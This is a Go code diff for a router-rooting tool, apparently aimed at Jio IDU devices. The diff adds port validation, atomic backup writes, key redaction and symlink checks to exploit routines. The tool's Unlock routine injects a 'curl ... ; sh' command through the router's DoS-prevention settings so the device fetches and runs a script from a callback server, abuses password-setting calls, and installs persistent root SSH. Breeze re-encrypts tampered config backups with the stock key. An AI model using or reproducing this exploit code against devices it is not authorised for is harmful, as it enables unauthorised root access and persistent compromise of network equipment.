@@ -550,6 +550,13 @@ func fallback(s, def string) string {
 	return s
 }
 
+func callbackTarget(addr string, port int) string {
+	if port <= 0 || port == 80 {
+		return addr
+	}
+	return fmt.Sprintf("%s:%d", addr, port)
+}
+
 func CallbackAddress(host, override string) (string, error) {
 	addr := override
 	if addr == "" {
@@ -687,15 +694,43 @@ type UnlockOptions struct {
 }
 
 func Unlock(ctx context.Context, cfg *sources.Config, api *Api, opts UnlockOptions, log *logx.Logger) error {
+	if opts.Port < 0 || opts.Port > 65535 {
+		return fmt.Errorf("invalid callback port %d (expected 1..65535)", opts.Port)
+	}
+	if opts.Port == 0 {
+		opts.Port = 80
+	}
+	var pubkey string
+	if opts.KeyPath != "" {
+		var err error
+		pubkey, err = ValidatePublicKey(opts.KeyPath)
+		if err != nil {
+			return err
+		}
+		if strings.HasPrefix(pubkey, "ssh-ed25519") {
+			log.Warn("Stock Dropbear 2020.81 often rejects Ed25519 keys; RSA (-t rsa) is recommended for stock unlock")
+		}
+	}
 	if opts.DryRun {
-		log.Info("[DRY-RUN] Unlock plan: router=%s port=%d key=%s force=%t", api.Base, opts.Port, fallback(opts.KeyPath, "none"), opts.Force)
+		addr := "<auto>"
+		if opts.AddressOverride != "" {
+			var err error
+			addr, err = CallbackAddress(api.Host, opts.AddressOverride)
+			if err != nil {
+				return err
+			}
+		} else if detected, derr := CallbackAddress(api.Host, ""); derr == nil {
+			addr = detected
+		}
+		log.Info("[DRY-RUN] Unlock plan: router=%s callback=%s key=%s force=%t",
+			api.Base, callbackTarget(addr, opts.Port), fallback(opts.KeyPath, "none"), opts.Force)
 		return nil
+	}
+	if err := sysx.RequireTools("ssh"); err != nil {
+		return err
 	}
 	if opts.Patience <= 0 {
 		opts.Patience = 15 * time.Minute
-	}
-	if opts.Port <= 0 {
-		opts.Port = 80
 	}
 
 	empty := ""
@@ -708,18 +743,6 @@ func Unlock(ctx context.Context, cfg *sources.Config, api *Api, opts UnlockOptio
 	if sshClient.Alive(ctx) {
 		log.OK("Root SSH is already enabled on %s", api.Host)
 		return nil
-	}
-
-	var pubkey string
-	if opts.KeyPath != "" {
-		var err error
-		pubkey, err = ValidatePublicKey(opts.KeyPath)
-		if err != nil {
-			return err
-		}
-		if strings.HasPrefix(pubkey, "ssh-ed25519") {
-			log.Warn("Stock Dropbear 2020.81 often rejects Ed25519 keys; RSA (-t rsa) is recommended for stock unlock")
-		}
 	}
 
 	if _, err := api.Connect(ctx, "admin", opts.Password, opts.Patience); err != nil {
@@ -736,13 +759,14 @@ func Unlock(ctx context.Context, cfg *sources.Config, api *Api, opts UnlockOptio
 	if err != nil {
 		return err
 	}
-	script := InstallerScript(addr, pubkey)
+	cbTarget := callbackTarget(addr, opts.Port)
+	script := InstallerScript(cbTarget, pubkey)
 	beacon, err := StartCallback(opts.Port, script)
 	if err != nil {
 		return err
 	}
 	defer beacon.Close()
-	log.Info("Callback HTTP server listening at http://%s:%d/", addr, opts.Port)
+	log.Info("Callback HTTP server listening at http://%s/", cbTarget)
 
 	runPasswordVector := func() error {
 		guest, err := api.GuestRecord(ctx)
@@ -768,7 +792,7 @@ func Unlock(ctx context.Context, cfg *sources.Config, api *Api, opts UnlockOptio
 			log.Warn("passwdHistory did not advance; continuing due to --force")
 		}
 		pl := NewInjector("", cfg.Defaults.StagingPath)
-		dl, err := pl.Download(addr)
+		dl, err := pl.Download(cbTarget)
 		if err != nil {
 			return err
 		}
@@ -792,11 +816,11 @@ func Unlock(ctx context.Context, cfg *sources.Config, api *Api, opts UnlockOptio
 			return fmt.Errorf("getDosPreventions failed: %v", err)
 		}
 		before, _ := reply["results"].(map[string]any)
-		payload, err := DosPayload(fmt.Sprintf("curl -s %s>%s; sh %s", addr, cfg.Defaults.StagingPath, cfg.Defaults.StagingPath))
+		payload, err := DosPayload(fmt.Sprintf("curl -s %s>%s; sh %s", cbTarget, cfg.Defaults.StagingPath, cfg.Defaults.StagingPath))
 		if err != nil {
 			return err
 		}
-		restore := map[string]any{}
+		restore := map[string]any{"icmpControlStatus": "0"}
 		for _, item := range [][3]string{
 			{"synPacketStatus", "synPackets", "128"},
 			{"udpConnectionStatus", "udpConnection", "64"},
@@ -870,12 +894,17 @@ func Unlock(ctx context.Context, cfg *sources.Config, api *Api, opts UnlockOptio
 			if beacon.Hits() > seen {
 				return fmt.Errorf("installer ran (%s) but Dropbear did not come up on port 22", beacon.LastHit())
 			}
-			log.Warn("Callback missed on port %d; checking direct payload fallback", opts.Port)
-			if directErr := tryDirectUnlock(ctx, api, opts, cfg, sshClient, pubkey, log); directErr != nil {
-				log.Debug("Direct unlock fallback failed: %v", directErr)
+			if !verdict.MethodClosed || opts.Force {
+				log.Warn("Callback missed on port %d; checking direct payload fallback", opts.Port)
+				if directErr := tryDirectUnlock(ctx, api, opts, cfg, sshClient, pubkey, log); directErr != nil {
+					log.Debug("Direct unlock fallback failed: %v", directErr)
+					continue
+				}
+			} else {
 				continue
 			}
 		}
+		_, _ = sshClient.Run(ctx, fmt.Sprintf("rm -f %q a /a", cfg.Defaults.StagingPath))
 		log.OK("Root SSH enabled and persistent (/etc/rc.d/S99idu-ssh)")
 		return nil
 	}
@@ -900,12 +929,12 @@ func tryDirectUnlock(ctx context.Context, api *Api, opts UnlockOptions, cfg *sou
 	if err != nil {
 		return err
 	}
-	if _, err := api.SetPassword(ctx, recID, p1); err != nil {
-		return err
+	if r, err := api.SetPassword(ctx, recID, p1); err != nil || !isReplyOK(r) {
+		return fmt.Errorf("direct unlock passwd stage failed: %v %v", err, r)
 	}
 	time.Sleep(time.Second)
-	if _, err := api.SetPassword(ctx, recID, p2); err != nil {
-		return err
+	if r, err := api.SetPassword(ctx, recID, p2); err != nil || !isReplyOK(r) {
+		return fmt.Errorf("direct unlock dropbear stage failed: %v %v", err, r)
 	}
 
 	empty := ""
@@ -943,7 +972,9 @@ func opensslCrypt(ctx context.Context, log *logx.Logger, decrypt bool, key, src,
 	if decrypt {
 		flag = "-d"
 	}
-	res, err := sysx.RunCmd(ctx, log, "openssl", "enc", "-pbkdf2", flag, "-aes256", "-k", key, "-in", src, "-out", dst)
+	log.RegisterSecret(key)
+	res, err := sysx.RunCmdEnv(ctx, log, map[string]string{"JIOIDU_OPENSSL_KEY": key},
+		"openssl", "enc", "-pbkdf2", flag, "-aes256", "-pass", "env:JIOIDU_OPENSSL_KEY", "-in", src, "-out", dst)
 	if err != nil {
 		return fmt.Errorf("openssl enc (%s) failed: %s", flag, strings.TrimSpace(res.Stderr))
 	}
@@ -1058,28 +1089,23 @@ func Breeze(ctx context.Context, cfg *sources.Config, opts BreezeOptions, log *l
 	if outPath == "" {
 		outPath = cfg.Defaults.BreezeOutput
 	}
-	srcAbs, _ := filepath.Abs(opts.Source)
-	outAbs, _ := filepath.Abs(outPath)
-	if opts.DryRun {
-		log.Info("[DRY-RUN] Breeze plan: source=%s out=%s key=%s force=%t", srcAbs, outAbs, fallback(opts.KeyPath, "none"), opts.Force)
-		return outAbs, nil
+	srcAbs, err := filepath.Abs(opts.Source)
+	if err != nil {
+		return "", err
+	}
+	outAbs, err := filepath.Abs(outPath)
+	if err != nil {
+		return "", err
 	}
 	if err := sysx.RequireTools("openssl"); err != nil {
 		return "", err
 	}
-	if _, err := os.Stat(srcAbs); err != nil {
-		return "", fmt.Errorf("backup file not found: %s", srcAbs)
-	}
 	if srcAbs == outAbs {
 		return "", errors.New("output path matches source; pick a separate --out")
-	}
-	if _, err := os.Stat(outAbs); err == nil && !opts.Force {
-		return "", fmt.Errorf("%s exists; pass --force to overwrite", outAbs)
 	}
 
 	var pubkey string
 	if opts.KeyPath != "" {
-		var err error
 		pubkey, err = ValidatePublicKey(opts.KeyPath)
 		if err != nil {
 			return "", err
@@ -1087,6 +1113,22 @@ func Breeze(ctx context.Context, cfg *sources.Config, opts BreezeOptions, log *l
 	}
 	if opts.RootPassword != "" && len(opts.RootPassword) < PasswordMin {
 		return "", fmt.Errorf("root password must be at least %d characters", PasswordMin)
+	}
+	if opts.DryRun {
+		if _, serr := os.Stat(srcAbs); serr != nil {
+			log.Warn("Source backup file not found yet: %s", srcAbs)
+		}
+		if opts.RootPassword == "" && pubkey == "" {
+			log.Warn("Neither --root-password nor --key specified; live run will require at least one")
+		}
+		log.Info("[DRY-RUN] Breeze plan: source=%s out=%s key=%s force=%t", srcAbs, outAbs, fallback(opts.KeyPath, "none"), opts.Force)
+		return outAbs, nil
+	}
+	if _, err := os.Stat(srcAbs); err != nil {
+		return "", fmt.Errorf("backup file not found: %s", srcAbs)
+	}
+	if _, err := os.Stat(outAbs); err == nil && !opts.Force {
+		return "", fmt.Errorf("%s exists; pass --force to overwrite", outAbs)
 	}
 	if opts.RootPassword == "" && pubkey == "" {
 		return "", errors.New("provide either --root-password or --key")
@@ -1187,18 +1229,30 @@ func Breeze(ctx context.Context, cfg *sources.Config, opts BreezeOptions, log *l
 	if err := packTarGzRoot(root, modTarGz); err != nil {
 		return "", err
 	}
-	if err := opensslCrypt(ctx, log, false, cfg.Defaults.StockBackupKey, modTarGz, outAbs); err != nil {
+	if err := os.MkdirAll(filepath.Dir(outAbs), 0o755); err != nil {
 		return "", err
 	}
-	_ = os.Chmod(outAbs, 0o600)
+	outTmpFile, err := os.CreateTemp(filepath.Dir(outAbs), ".breeze-*.tmp")
+	if err != nil {
+		return "", err
+	}
+	outTmp := outTmpFile.Name()
+	_ = outTmpFile.Close()
+	defer os.Remove(outTmp)
+
+	if err := opensslCrypt(ctx, log, false, cfg.Defaults.StockBackupKey, modTarGz, outTmp); err != nil {
+		return "", err
+	}
+	_ = os.Chmod(outTmp, 0o600)
 
 	verifyTarGz := filepath.Join(work, "verify.tar.gz")
-	if err := opensslCrypt(ctx, log, true, cfg.Defaults.StockBackupKey, outAbs, verifyTarGz); err != nil {
-		_ = os.Remove(outAbs)
+	if err := opensslCrypt(ctx, log, true, cfg.Defaults.StockBackupKey, outTmp, verifyTarGz); err != nil {
 		return "", err
 	}
 	if err := verifyModArchive(verifyTarGz); err != nil {
-		_ = os.Remove(outAbs)
+		return "", err
+	}
+	if err := os.Rename(outTmp, outAbs); err != nil {
 		return "", err
 	}
 	log.OK("Modified encrypted backup verified: %s (chmod 600)", outAbs)
@@ -1206,13 +1260,28 @@ func Breeze(ctx context.Context, cfg *sources.Config, opts BreezeOptions, log *l
 }
 
 func safeHookDest(root, rel string) (string, error) {
-	base, _ := filepath.EvalSymlinks(root)
-	dest := filepath.Join(base, filepath.FromSlash(rel))
-	if st, err := os.Lstat(dest); err == nil && (st.Mode()&os.ModeSymlink != 0) {
-		return "", fmt.Errorf("hook path is a symlink: %s", rel)
+	base, err := filepath.EvalSymlinks(root)
+	if err != nil {
+		return "", err
 	}
-	if dest != base && !strings.HasPrefix(dest, base+string(filepath.Separator)) {
+	cleaned := filepath.FromSlash(rel)
+	if filepath.IsAbs(cleaned) {
+		return "", fmt.Errorf("hook path must be relative: %s", rel)
+	}
+	dest := filepath.Join(base, cleaned)
+	relCheck, err := filepath.Rel(base, dest)
+	if err != nil || relCheck == ".." || strings.HasPrefix(relCheck, ".."+string(filepath.Separator)) {
 		return "", fmt.Errorf("hook path escapes archive: %s", rel)
+	}
+	cur := base
+	for _, seg := range strings.Split(relCheck, string(filepath.Separator)) {
+		if seg == "" || seg == "." {
+			continue
+		}
+		cur = filepath.Join(cur, seg)
+		if st, lerr := os.Lstat(cur); lerr == nil && (st.Mode()&os.ModeSymlink != 0) {
+			return "", fmt.Errorf("hook path traverses symlink: %s", cur)
+		}
 	}
 	if err := os.MkdirAll(filepath.Dir(dest), 0o755); err != nil {
 		return "", err
